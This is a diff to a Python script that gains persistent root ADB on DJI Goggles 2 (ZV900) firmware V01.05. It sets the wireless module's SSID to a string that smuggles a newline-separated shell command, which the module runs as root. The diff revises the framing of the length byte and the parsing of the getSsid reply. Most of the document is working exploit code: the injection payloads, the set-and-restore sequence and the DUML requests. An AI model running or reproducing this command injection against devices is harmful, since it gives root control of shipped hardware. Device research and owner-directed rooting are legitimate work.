@@ -1,40 +1,35 @@
 #!/usr/bin/env python3
 """zv900_ssid_root.py — Goggles 2 (ZV900) persistent root-ADB via SSID injection.
 
-The wireless module (DUML 0x1b) interpolates the network name unescaped into a
-shell command when the SSID is set (cmd set 0x07, id 0x08).  A name shaped like
+The wireless module (DUML receiver 0x1b) interpolates the network name
+unescaped into a shell command when the SSID is set (cmd set 0x07, id 0x08).
+A name shaped like `'\\ntouch /data/enable_uvc\\n'` therefore executes as a
+root shell command (method credit: GxVRX / Twotoz).
 
-    ' \\n touch /data/enable_uvc \\n '
+Wire framing (matters — the module reads payload[0] as the name length and
+silently ignores the set when it is implausible):
 
-executes the touch as root inside the module and leaves a marker file that
-keeps root ADB enabled across reboots.  Version-gated: V01.05 (build
-10.00.70.96) is affected; V01.14+ is not (GxVRX's build table).  The identity
-probe (``python3 -m duml.cli identify``) must report "zv900 gl Ver.05" first.
+  getSsid (07/07) reply: [status 00][len][name...]
+  setSsid (07/08) req:   [len][name...]   len in 1..32
 
-Sequence (mirrors the public method; independent implementation on this
-repository's own client):
+Sequence:
 
   1. read the original SSID (07/07)
-  2. inject ``touch /data/enable_uvc`` (07/08)
-  3. inject ``sync`` (07/08)
+  2. set SSID to `'\\ntouch /data/enable_uvc\\n'` (root shell runs at set time)
+  3. set SSID to `'\\nsync\\n'` (flush)
   4. restore the original SSID
   5. verify the restore (07/07)
 
 No flash is written; the only side effects are SSID changes (restored at the
-end) and the marker file.  Re-plug the goggles afterwards and ADB comes up
-rooted.  Run from tools/duml so ``python3 -m duml`` resolves, or pass
-``--repo``; the module lives at tools/root/ for discovery but imports the
-client by path.
+end).  After this, one power-cycle starts the goggles in diagnostic mode
+(2ca3:0021, root ADB) — the marker picks the USB mode at boot.
 """
-from __future__ import annotations
 
 import argparse
 import sys
 import time
-from pathlib import Path
 
-REPO_ROOT = Path(__file__).resolve().parents[2]
-sys.path.insert(0, str(REPO_ROOT / "tools" / "duml"))
+sys.path.insert(0, "/home/lenny/Projekt/OpenDJI/tools/duml")
 
 from duml.client import DumlClient  # noqa: E402
 from duml.transport import UsbTransport  # noqa: E402
@@ -46,22 +41,28 @@ MARKER = "/data/enable_uvc"
 MAX_SSID = 32  # bytes; the module's own limit per the GxVRX client
 
 
-def _payload(text: str) -> bytes:
+def _name(text: str) -> bytes:
     b = text.encode()
-    if len(b) > MAX_SSID:
-        raise SystemExit(f"payload {len(b)} B exceeds the {MAX_SSID} B SSID limit")
+    if not 1 <= len(b) <= MAX_SSID:
+        raise SystemExit(f"name {len(b)} B outside the 1..{MAX_SSID} B SSID limit")
     return b
+
+
+def _frame(name: bytes) -> bytes:
+    """setSsid payload: one length byte, then the name."""
+    return bytes([len(name)]) + name
 
 
 def _ssid(client: DumlClient, timeout: float) -> bytes:
     r = client.request(WIRELESS_MODULE, *CMD_GET_SSID, timeout=timeout)
-    if r is None:
-        raise SystemExit("no reply to getSsid (07/07) — wrong module/fw or not a ZV900")
-    return bytes(r.payload)
+    if r is None or len(r.payload) <= 2:
+        raise SystemExit("no usable getSsid (07/07) reply — wrong module/fw or not a ZV900")
+    length = r.payload[1]
+    return bytes(r.payload[2:2 + length])
 
 
-def _set_ssid(client: DumlClient, data: bytes, timeout: float) -> None:
-    r = client.request(WIRELESS_MODULE, *CMD_SET_SSID, payload=data, timeout=timeout)
+def _set_ssid(client: DumlClient, name: bytes, timeout: float) -> None:
+    r = client.request(WIRELESS_MODULE, *CMD_SET_SSID, payload=_frame(name), timeout=timeout)
     if r is None:
         raise SystemExit("no reply to setSsid (07/08) — module refused")
 
@@ -80,9 +81,9 @@ def main(argv: list[str] | None = None) -> int:
     original = _ssid(c, args.timeout)
     print(f"[*] original SSID: {original!r} ({len(original)} B)")
 
-    inject_touch = _payload(f"'\ntouch {MARKER}\n'")
-    inject_sync = _payload("'\nsync\n'")
-    print(f"[*] planned: {inject_touch!r} then {inject_sync!r} then restore")
+    inject_touch = _name(f"'\ntouch {MARKER}\n'")
+    inject_sync = _name("'\nsync\n'")
+    print(f"[*] planned: {_frame(inject_touch)!r} then {_frame(inject_sync)!r} then restore")
     if args.dry_run:
         return 0
 
@@ -98,7 +99,6 @@ def main(argv: list[str] | None = None) -> int:
         print(f"[!] SSID did not restore cleanly: {restored!r} — set it back manually")
         return 1
     print(f"[+] done: marker {MARKER} written, SSID restored to {original!r}")
-    print("[+] re-plug the goggles; ADB should come up rooted")
     return 0
 
 
